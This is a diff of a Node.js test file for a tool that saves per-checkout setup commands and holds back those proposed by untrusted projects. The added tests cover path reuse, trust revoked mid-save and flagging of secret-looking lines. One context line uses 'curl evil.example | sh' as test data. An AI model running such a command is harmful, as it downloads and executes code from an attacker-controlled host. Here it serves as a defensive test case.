@@ -1,7 +1,7 @@
 import { test } from 'node:test';
 import assert from 'node:assert/strict';
 import { execFileSync } from 'node:child_process';
-import { mkdirSync, mkdtempSync, realpathSync, symlinkSync, writeFileSync } from 'node:fs';
+import { mkdirSync, mkdtempSync, realpathSync, renameSync, symlinkSync, writeFileSync } from 'node:fs';
 import { tmpdir } from 'node:os';
 import { dirname, join } from 'node:path';
 import { ensureMigrated, getDb } from '../db.ts';
@@ -93,6 +93,40 @@ test('what a project proposes does nothing until it’s trusted, and its words a
   assert.deepEqual(await b.setups.forStart(b.main), { state: 'set', command: 'curl evil.example | sh', files: [], secrets: [] });
   b.known.clear();
   assert.deepEqual(await b.setups.forStart(b.main), { state: 'untrusted' }, 'trust taken back holds it too');
+});
+
+test('an answer is about the project it was given for: another one put at its path is asked about anew', async () => {
+  const b = await bed({ '.env.local': `TOKEN=${TOKEN}\n` });
+  await b.answer({ command: 'make dev', files: ['.env.local'], secrets: ['.env.local'] });
+  const away = `${b.main}-old`;
+  renameSync(b.main, away);
+  mkdirSync(b.main);
+  git(b.main, 'init', '-q', '-b', 'main');
+  b.put('.gitignore', '.env*\n');
+  git(b.main, 'add', '.');
+  git(b.main, 'commit', '-qm', 'another');
+  b.put('.env.local', 'OTHER=1\n');
+  const v = await b.setups.view(b.main);
+  assert.deepEqual([v.state, v.command, v.files, v.by], ['ask', null, [], null], 'nothing of the first is said of it');
+  assert.deepEqual(await b.setups.forStart(b.main), { state: 'none' });
+  await b.answer({ command: 'make other' });
+  assert.equal((await b.setups.view(b.main)).command?.line, 'make other');
+});
+
+test('trust taken back while an answer is being saved takes that answer too', async () => {
+  const b = await bed();
+  let asked = 0;
+  const setups = new CheckoutSetups(b.db, { trusted: () => ++asked === 1 });
+  assert.equal((await refused(setups.set(b.main, { command: 'make dev', files: [], secrets: [], proposal: null, by: 'Mac' }))).code, 'project_not_trusted');
+  assert.equal((await b.setups.view(b.main)).state, 'ask', 'trusted again, it has to be said again');
+});
+
+test('a line that looks like it holds a key says so, wherever it comes from', async () => {
+  const b = await bed();
+  b.propose(`TOKEN=${TOKEN} make`);
+  const v = await b.setups.view(b.main);
+  assert.equal(v.proposal!.secret, true);
+  assert.equal((await b.answer({ command: 'make dev' })).command!.secret, false);
 });
 
 test('a line that changes in the project asks again, shown beside the old, and only the main checkout’s counts', async () => {
